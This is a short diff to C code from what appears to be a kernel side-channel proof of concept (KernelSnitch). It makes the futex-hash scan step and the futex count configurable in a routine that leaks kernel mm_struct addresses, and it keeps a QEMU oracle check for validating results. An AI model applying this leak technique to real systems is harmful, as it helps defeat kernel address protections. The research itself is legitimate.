@@ -934,8 +934,13 @@ static int controlled_mm_valid(uintptr_t mm) {
   uintptr_t base = mm & ~(ORDER3_SIZE - 1);
   uintptr_t offset = mm - base;
 
+#ifdef KERNELSNITCH_SCAN_STEP
+  return controlled_mm_zone_of(mm) != CONTROLLED_MM_INVALID &&
+         offset < ORDER3_SIZE && offset % KERNELSNITCH_SCAN_STEP == 0;
+#else
   return controlled_mm_zone_of(mm) != CONTROLLED_MM_INVALID &&
          offset < ORDER3_SIZE && offset % MM_STRUCT_SZ == 0;
+#endif
 }
 
 static uintptr_t controlled_mm_match_page(
@@ -943,8 +948,13 @@ static uintptr_t controlled_mm_match_page(
   uintptr_t found = (uintptr_t)-1;
   size_t count = 0;
 
+#ifdef KERNELSNITCH_SCAN_STEP
+  const uintptr_t candidate_step = KERNELSNITCH_SCAN_STEP;
+#else
+  const uintptr_t candidate_step = MM_STRUCT_SZ;
+#endif
   for (uintptr_t candidate = base; candidate < base + ORDER3_SIZE;
-       candidate += MM_STRUCT_SZ) {
+       candidate += candidate_step) {
     size_t hash = futex_hash(state->futex_addrs[0], candidate);
     size_t matches = 1;
 
@@ -1089,7 +1099,12 @@ static int controlled_mm_leak(size_t cpu_count, uintptr_t hint,
     if (!state) {
       return -1;
     }
+#ifdef CONTROLLED_KSNITCH_APPENDED_FUTEXES
+    kernelsnitch_set_profile(state, CONTROLLED_KSNITCH_APPENDED_FUTEXES,
+                             REPEAT_MEASUREMENT, AVERAGE);
+#else
     kernelsnitch_set_profile(state, 256, REPEAT_MEASUREMENT, AVERAGE);
+#endif
 #ifdef QEMU_MM_TRACE_VALIDATE
     uintptr_t oracle_mm = 0;
     if (!qemu_mm_trace_drain()) {
